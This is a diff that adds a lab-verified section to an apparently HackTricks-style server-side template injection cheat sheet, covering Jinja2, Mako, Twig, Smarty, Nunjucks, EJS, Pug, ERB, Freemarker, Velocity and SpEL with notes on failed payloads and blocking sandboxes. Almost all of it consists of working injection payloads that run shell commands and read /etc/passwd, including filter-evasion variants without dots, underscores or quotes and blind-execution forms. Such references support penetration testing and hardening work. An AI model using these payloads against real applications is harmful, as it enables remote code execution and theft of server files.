@@ -1,5 +1,210 @@
 # Server Side Template Injection (SSTI)
 
+## Tested on current versions
+
+{% hint style="info" %}
+This section was reproduced in a lab on: Jinja2 3.1.6 (Flask 3.1.3), Mako 1.4.3, Twig 3.31.1, Smarty 4.6.0 and 5.9.0, Nunjucks 3.2.4, EJS 7.0.2, Pug 3.0.4, Handlebars 4.7.8, ERB 4.0.3 (Ruby 3.3), Freemarker 2.3.34, Velocity 2.4.1, Pebble 3.2.4 and Spring SpEL 6.2.1. The rest of the page is the older collection, and the payloads from it that failed in the lab are listed here.
+{% endhint %}
+
+### Jinja2
+
+```python
+{% raw %}
+#Work in Flask and in a plain jinja2.Template (no Flask objects needed)
+{{ lipsum.__globals__.os.popen('id').read() }}
+{{ cycler.__init__.__globals__.os.popen('id').read() }}
+{{ joiner.__init__.__globals__.os.popen('id').read() }}
+{{ namespace.__init__.__globals__.os.popen('id').read() }}
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+{{ cycler.__init__.__globals__.__builtins__.open('/etc/passwd').read() }}
+
+#Flask only
+{{ url_for.__globals__.os.popen('id').read() }}
+{{ config.__class__.__init__.__globals__['os'].popen('id').read() }}
+{{ request.application.__globals__.__builtins__.__import__('os').popen('id').read() }}
+{{ g.pop.__globals__.__builtins__.__import__('os').popen('id').read() }}
+{{ session.__class__.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+{{ get_flashed_messages.__globals__.__builtins__.open("/etc/passwd").read() }}
+
+#Without {{ }}
+{% print(lipsum.__globals__.os.popen('id').read()) %}
+{% with a = lipsum.__globals__.os.popen('id').read() %}{{ a }}{% endwith %}
+
+#Blind, without {{ }} and without output
+{% if lipsum.__globals__.os.system('id') %}{% endif %}
+{% set x = lipsum.__globals__.os.system('id') %}
+
+#Without dots
+{{ lipsum['__globals__']['os']['popen']('id')['read']() }}
+{{ lipsum|attr('__globals__')|attr('__getitem__')('os')|attr('popen')('id')|attr('read')() }}
+
+#Without underscores
+{{ lipsum|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('os')|attr('popen')('id')|attr('read')() }}
+
+#Without quotes: strings built from keyword names
+{{ lipsum|attr(dict(__globals__=1)|first)|attr(dict(__getitem__=1)|first)(dict(os=1)|first)|attr(dict(popen=1)|first)(dict(id=1)|first)|attr(dict(read=1)|first)() }}
+
+#Without quotes and without underscores: strings built from char codes
+{{ lipsum|attr(('%c'*11)%(95,95,103,108,111,98,97,108,115,95,95))|attr(('%c'*11)%(95,95,103,101,116,105,116,101,109,95,95))(('%c'*2)%(111,115))|attr(('%c'*5)%(112,111,112,101,110))(('%c'*2)%(105,100))|attr(('%c'*4)%(114,101,97,100))() }}
+
+#Without quotes, underscores or dots in the template: everything in the query string (Flask)
+#?a=__globals__&o=os&p=popen&c=id&r=read
+{{ lipsum[request.args.a][request.args.o][request.args.p](request.args.c)[request.args.r]() }}
+{% endraw %}
+```
+
+* Failed (Python 2 era indexes): `''.__class__.__mro__[2].__subclasses__()[40](...)` and `config.items()[4][1]...`.
+* `SandboxedEnvironment` blocked the `__globals__` and `__init__` payloads (`SecurityError`).
+
+### Mako
+
+```python
+${__import__('os').popen('id').read()}
+<%import os%>${os.popen('id').read()}
+<%! import os %>${os.popen('id').read()}
+${self.module.cache.util.os.system("id")}
+${self.module.runtime.util.os.system("id")}
+```
+
+Of the 54 `${self...}` paths listed below, 33 executed on Mako 1.4.3. All 21 that failed go through `compat.inspect`.
+
+### Twig
+
+```php
+{% raw %}
+#Command execution, Twig 3.31.1 without sandbox
+{{['id']|filter('system')}}
+{{['id']|map('system')|join}}
+{{['id',1]|sort('system')|join}}
+{{['id']|find('system')}}
+{{['id']|filter('passthru')}}
+{{['cat$IFS/etc/passwd']|filter('system')}}
+
+#Blind, without {{ }}
+{% for a in ['id']|filter('system') %}{% endfor %}
+
+#File read
+{{['/etc/passwd']|map('file_get_contents')|join}}
+{% endraw %}
+```
+
+* Failed on Twig 3: `_self.env.registerUndefinedFilterCallback` (Twig 1 only), `file_excerpt` (not a core filter), `reduce('system')`, `map('exec')`, `map('shell_exec')` (wrong number of arguments for those functions), `include('/etc/passwd')` and `source('/etc/passwd')` (template not found).
+* With the sandbox extension enabled, `filter('system')` is rejected: `The callable passed to the "filter" filter must be a Closure in sandbox mode`.
+
+### Smarty
+
+```php
+#Smarty 4.6.0
+{system('id')}
+{passthru('id')}
+{'id'|system}
+{'id'|shell_exec}
+{if system('id')}{/if}
+{'/etc/passwd'|file_get_contents}
+
+#Smarty 4.6.0 and 5.9.0: file read
+{fetch file='/etc/passwd'}
+{include file='/etc/passwd'}
+```
+
+* Smarty 5.9.0: every PHP function payload failed (`unknown modifier`). Only `{fetch}` and `{include}` worked, so on Smarty 5 expect file read, not command execution.
+* Failed on both: `{php}...{/php}` and `{Smarty_Internal_Write_File::writeFile(...)}`.
+
+### Nunjucks
+
+```javascript
+{% raw %}
+{{range.constructor("return process.mainModule.require('child_process').execSync('id')")()}}
+{{cycler.constructor("return process.mainModule.require('child_process').execSync('id')")()}}
+{{joiner.constructor("return process.mainModule.require('child_process').execSync('id')")()}}
+{{"".constructor.constructor("return process.mainModule.require('child_process').execSync('id')")()}}
+{% endraw %}
+```
+
+Failed: the same payloads with a bare `require(...)`. Inside `Function()` there is no `require`, use `process.mainModule.require`.
+
+### EJS
+
+```javascript
+<%= process.mainModule.require('child_process').execSync('id') %>
+```
+
+Failed: bare `require(...)` (`require is not defined`) and `<%- include('/etc/passwd') %>` (EJS appends `.ejs` to the path).
+
+### Pug
+
+```javascript
+#{process.mainModule.require('child_process').execSync('id')}
+
+- var x = global.process.mainModule.require('child_process').execSync('id')
+= x
+```
+
+### Handlebars
+
+The long `{{#with "s" as |string|}}` payload below did **not** execute on Handlebars 4.7.8 (`Access has been denied to resolve the property "split"`), and it did not execute on 4.0.13 in the lab either.
+
+### ERB
+
+```ruby
+<%= `id` %>
+<%= %x(id) %>
+<%= IO.popen('id').readlines() %>
+<%= IO.read('|id') %>
+<%= open('|id').read %>
+<%= send(:system, 'id') %>
+<%= Kernel.send(:`, 'id') %>
+<%= File.read('/etc/passwd') %>
+```
+
+Failed: the `open4` payload (the gem is not installed by default).
+
+### Freemarker
+
+```java
+<#assign ex = "freemarker.template.utility.Execute"?new()>${ ex("id")}
+${"freemarker.template.utility.Execute"?new()("id")}
+<#assign c="freemarker.template.utility.ObjectConstructor"?new()>${c("java.lang.ProcessBuilder","touch","/tmp/pwned").start()}
+```
+
+* Failed with the default configuration: the square bracket form `[#assign ...]` and `${product.getClass()...}` (the default object wrapper does not expose `getClass`).
+* With `setNewBuiltinClassResolver(TemplateClassResolver.SAFER_RESOLVER)` every `?new()` payload is rejected.
+
+### Velocity
+
+```java
+//No tools in the context needed, any string gives access to Class.forName
+#set($x='')#set($rt=$x.class.forName('java.lang.Runtime'))#set($ex=$rt.getRuntime().exec('id'))$ex.waitFor()
+
+//With command output
+#set($x='')#set($sc=$x.class.forName('java.util.Scanner'))#set($p=$x.class.forName('java.lang.Runtime').getRuntime().exec('id'))$p.waitFor()#set($is=$p.getInputStream())#set($s=$sc.getConstructor($x.class.forName('java.io.InputStream')).newInstance($is))$s.useDelimiter('\\A').next()
+```
+
+Failed on a plain engine: the `$class.inspect(...)` payload. It needs the `ClassTool` from velocity-tools in the context.
+
+### Pebble
+
+Every payload failed on Pebble 3.2.4, including the `getClass().forName(...)` one below: `For security reasons access to public final native java.lang.Class java.lang.Object.getClass() is denied`.
+
+### Spring Expression Language (SpEL)
+
+```java
+//Command output in the result
+new String(T(java.lang.Runtime).getRuntime().exec('id').getInputStream().readAllBytes())
+new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec('id').getInputStream()).useDelimiter('\\A').next()
+T(org.springframework.util.StreamUtils).copyToString(T(java.lang.Runtime).getRuntime().exec('id').getInputStream(), T(java.nio.charset.StandardCharsets).UTF_8)
+
+//Blind
+T(java.lang.Runtime).getRuntime().exec('id').waitFor()
+new java.lang.ProcessBuilder(new String[]{'touch','/tmp/pwned'}).start().waitFor()
+''.getClass().forName('java.lang.Runtime').getMethod('getRuntime').invoke(null).exec('id').waitFor()
+
+//File read
+T(java.nio.file.Files).readString(T(java.nio.file.Paths).get('/etc/passwd'))
+```
+
+All of them need a `StandardEvaluationContext`. With `SimpleEvaluationContext` every payload failed (`Type cannot be found`).
+
 ## ASP.NET
 
 ### Razor
